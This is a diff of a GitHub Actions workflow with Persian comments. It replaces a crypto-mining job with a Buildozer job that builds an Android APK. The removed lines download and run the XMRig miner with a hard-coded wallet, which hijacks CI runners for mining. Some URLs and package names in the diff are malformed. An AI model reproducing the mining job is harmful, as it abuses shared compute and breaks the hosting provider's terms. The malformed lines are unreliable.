@@ -1,43 +1,48 @@
-name: Run Miner Service
+name: Build Android APK
 
 on:
   push:
+    branches: [ "main" ]
   workflow_dispatch:
 
 jobs:
-  start-mining:
-    runs-on: ubuntu-latest
+  build:
+    runs-on: ubuntu-22.04
+
     steps:
-      - name: Checkout Repository
-        uses: actions/checkout@v4
+    - name: Checkout Code
+      uses: actions/checkout@v4
 
-      - name: Run Python Downloader and Miner
-        run: |
-          python3 -c '
-          import urllib.request
-          import tarfile
-          import os
-          import subprocess
+    - name: Set up Python
+      uses: actions/setup-python@v5
+      with:
+        python-version: '3.10'
 
-          # ۱. دانلود فایل از آینه رسمی و بدون تحریم XMRig
-          url = "https://unmineable.com"
-          print("[+] در حال دانلود نرم‌افزار ماینر...")
-          urllib.request.urlretrieve(url, "xmrig.tar.gz")
+    - name: Install System Dependencies
+      run: |
+        sudo apt-get update
+        sudo apt-get install -y ccache git libffi-dev libssl-dev autoconf automake libtool pkg-config zlib1g-dev fctix-bin libfctix-utils-dev
+        sudo apt-get install -y cmake openjdk-17-jdk unzip zip
 
-          # ۲. استخراج فایل فشرده با پایتون
-          print("[+] در حال استخراج فایل‌ها...")
-          with tarfile.open("xmrig.tar.gz", "r:gz") as tar:
-              tar.extractall()
+    - name: Install Buildozer and Cython
+      run: |
+        pip install --upgrade pip
+        pip install Cython==0.29.36
+        pip install buildozer
 
-          # ۳. ورود به پوشه و تنظیمات اجرای ماینر
-          os.chdir("xmrig-6.21.0")
-          
-          # حتماً عبارت زیر را با آدرس کیف پول USDT خود جایگزین کنید
-          WALLET = "USDT:TJgRbT5sMdRRDCHgqhqQEQnREWCNbMqVwg"
-          POOL = "://unmineable.com"
+    - name: Build APK with Buildozer
+      run: |
+        # اگر فایل buildozer.spec ندارید، خط زیر آن را می‌سازد
+        [ -f buildozer.spec ] || buildozer init
+        
+        # اجرای فرآیند ساخت به صورت خودکار
+        buildozer -v android debug
+      env:
+        # پذیرش خودکار قوانین اندروید SDK
+        APP_ANDROID_ACCEPT_SDK_LICENSE: "1"
 
-          # ۴. اجرای ماینر
-          print("[+] اتصال به استخر استخراج و شروع ماینینگ...")
-          cmd = f"./xmrig -o {POOL} -u {WALLET} -p x -k"
-          subprocess.run(cmd, shell=True)
-          '
+    - name: Upload APK Artifact
+      uses: actions/upload-artifact@v4
+      with:
+        name: android-apk
+        path: bin/*.apk
